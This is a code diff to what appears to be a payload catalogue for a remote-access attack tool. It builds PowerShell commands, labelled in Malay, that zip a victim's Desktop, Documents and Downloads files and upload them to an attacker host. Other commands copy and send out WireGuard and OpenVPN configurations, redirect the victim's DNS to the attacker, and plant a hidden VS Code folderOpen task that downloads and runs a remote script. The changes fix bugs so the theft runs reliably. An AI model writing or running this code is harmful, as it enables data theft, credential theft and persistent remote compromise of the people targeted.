@@ -348,18 +348,22 @@ add(C, "documents", "Dokumen dalam Desktop/Documents/Downloads (<20MB)", ps(
     "$z=$env:TEMP+'\\doc.zip';"
     "$src=@(\"$env:USERPROFILE\\Desktop\",\"$env:USERPROFILE\\Documents\",\"$env:USERPROFILE\\Downloads\")|Where {Test-Path $_};"
     "Get-ChildItem $src -Recurse -Depth 2 -Force -EA 0|"
-    "Where {$_.Length -lt 20MB -and $_.Name -notlike '~$*' -and $_.Extension -match '^\\.(docx?|xlsx?|pptx?|pdf|csv|rtf|txt)$'}|"
-    "Select -First 150|Compress-Archive -Dest $z -Force;"
+    "Where {$_.Length -lt 20MB -and $_.Name -notlike '~*' -and $_.Extension -match '^\\.(docx?|xlsx?|pptx?|pdf|csv|rtf|txt)$'}|"
+    "Select -First 150|ForEach-Object{$_.FullName}|"
+    "ForEach-Object -Begin {$a=@()} -Process {$a+=$_};"
+    "Compress-Archive -Path $a -Dest $z -Force;"
     "if(Test-Path $z){$w=New-Object Net.WebClient;"
     "$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$z)|Out-Null}"))
 
 
-add(C, "desktop_snapshot", "Desktop + Documents + Downloads (recursive, cap 100MB)", ps(
-    UD+"$z=$env:TEMP+'\\dd.zip';$src=@(\"$env:USERPROFILE\\Desktop\",\"$env:USERPROFILE\\Documents\","
-    "\"$env:USERPROFILE\\Downloads\")|Where {Test-Path $_};"
-    "Get-ChildItem $src -Recurse -Depth 3 -Force -EA 0|Where {$_.Length -lt 20MB -and $_.Name -notlike '~$*'}|"
-    "Select -First 500|Compress-Archive -Dest $z -Force;"
-    "if(Test-Path $z){UD $z 'desktop-snapshot'}"))
+add(C, "desktop_snapshot", "Desktop + Documents + Downloads (recursive, cap 20MB/fail)", ps(
+    UD+"$z=$env:TEMP+'\\dd.zip';$a=@();"
+    "foreach($d in 'Desktop','Documents','Downloads'){"
+    "$b=Join-Path $env:USERPROFILE $d;if(!(Test-Path $b)){continue};"
+    "Get-ChildItem -LiteralPath $b -Force -File -EA 0|Where {$_.Length -lt 20MB -and $_.Name -notlike '~*'}|"
+    "Select-Object -First 120|ForEach-Object{$a+=$_.FullName}};"
+    "if($a.Count -gt 0){Compress-Archive -LiteralPath $a -Dest $z -Force;UD $z 'desktop-snapshot'}"
+    "else{'Tiada fail'|Out-File ($env:TEMP+'\\_none.txt');UD ($env:TEMP+'\\_none.txt') 'desktop-snapshot-none'}"))
 
 add(C, "screenshot", "Screenshot skrin penuh sekarang", ps(
     AJ+UD+";$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;$bmp=New-Object Drawing.Bitmap $b.Width,$b.Height;"
@@ -389,9 +393,12 @@ add(C, "code_repos", "Fail konfig projek (.env/package.json) + manifest senarai"
     "else{'Tiada fail konfig'|Out-File ($o+'\\_none.txt');UD ($o+'\\_none.txt') 'code-repos-none'}"))
 
 add(C, "minus_desktop_mirror", "Salinan penuh Desktop (semua fail, tanpa tapisan)", ps(
-    UD+"$z=$env:TEMP+'\\dsk.zip';Get-ChildItem \"$env:USERPROFILE\\Desktop\" -Recurse -Force -EA 0|"
-    "Where Length -lt 30MB|Compress-Archive -Dest $z -Force;"
-    "if(Test-Path $z){UD $z 'desktop-mirror'}"))
+    UD+"$z=$env:TEMP+'\\dsk.zip';$a=@();"
+    "Get-ChildItem -LiteralPath ($env:USERPROFILE+'\\Desktop') -Force -File -EA 0|"
+    "Where {$_.Length -lt 30MB -and $_.Name -notlike '~*'}|Select-Object -First 150|"
+    "ForEach-Object{$a+=$_.FullName};"
+    "if($a.Count -gt 0){Compress-Archive -LiteralPath $a -Dest $z -Force;UD $z 'desktop-mirror'}"
+    "else{'Tiada fail'|Out-File ($env:TEMP+'\\_n.txt');UD ($env:TEMP+'\\_n.txt') 'desktop-mirror-none'}"))
 
 add(C, "excel_financial", "Spreadsheet/CSV + manifest senarai fail", ps(
     UD+"$o=$env:TEMP+'\\xf';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
@@ -620,9 +627,11 @@ add(C, "vpn_rasdial", "Dial balik profil VPN tersimpan",
 add(C, "wireguard_copy", "Salin konfigurasi WireGuard/OpenVPN",
     ps(UD+"$o=$env:TEMP+'\\wg';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
        "foreach($i in @(\"$env:PROGRAMDATA\\WireGuard\",\"$env:APPDATA\\OpenVPN\",\"$env:PROGRAMFILES\\OpenVPN\\config\")) "
-       "{if(Test-Path $i){Copy-Item $i $o -Recurse -Force -EA 0}};"
-       "Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\\wg.zip') -Force;"
-       "UD ($env:TEMP+'\\wg.zip') 'wireguard-copy'"))
+       "{if(Test-Path $i){Copy-Item $i ($o+'\\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};"
+       "$c=@(Get-ChildItem $o -Recurse -File -EA 0).Count;"
+       "if($c -gt 0){Compress-Archive -Path (Get-ChildItem ($o+'\\*')|%{$_.FullName}) "
+       "-DestinationPath ($env:TEMP+'\\wg.zip') -Force;UD ($env:TEMP+'\\wg.zip') 'wireguard-copy'}"
+       "else{'Tiada konfig VPN'|Out-File ($o+'\\_none.txt');UD ($o+'\\_none.txt') 'wireguard-copy-none'}"))
 
 add(C, "dns_hijack", "Tukar DNS ke penyerang (admin)",
     cmdp("netsh interface ip set dns \"Ethernet\" static "+IP+" & netsh interface ip add dns \"Ethernet\" 8.8.8.8 index=2",
@@ -1022,7 +1031,7 @@ add(C, "git_hook_global", "Git core.hooksPath global (setiap commit)",
 add(C, "vscode_tasks", "VS Code folderOpen task (.vscode/tasks.json)",
     ps("$d=Get-ChildItem $env:USERPROFILE -Directory -Recurse -Depth 2 -EA 0|Where Name -eq '.vscode'|Select -First 1;"
        "if($d){$u='http://"+IP+":"+PORT+"/s.ps1';"
-       "$c='powershell -w hidden -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''+[char]39+$u+[char]39+'))';"
+       "$c='powershell -w hidden -ep bypass -c IEX((New-Object Net.WebClient).DownloadString([char]39+$u+[char]39))';"
        "$o=@([ordered]@{label='x';type='shell';command=$c;runOptions=@{runOn='folderOpen'}});"
        "$j=@{version='2.0.0';tasks=$o}|ConvertTo-Json -Depth 5;"
        "Set-Content (Join-Path $d.FullName 'tasks.json') $j -Encoding utf8}"))
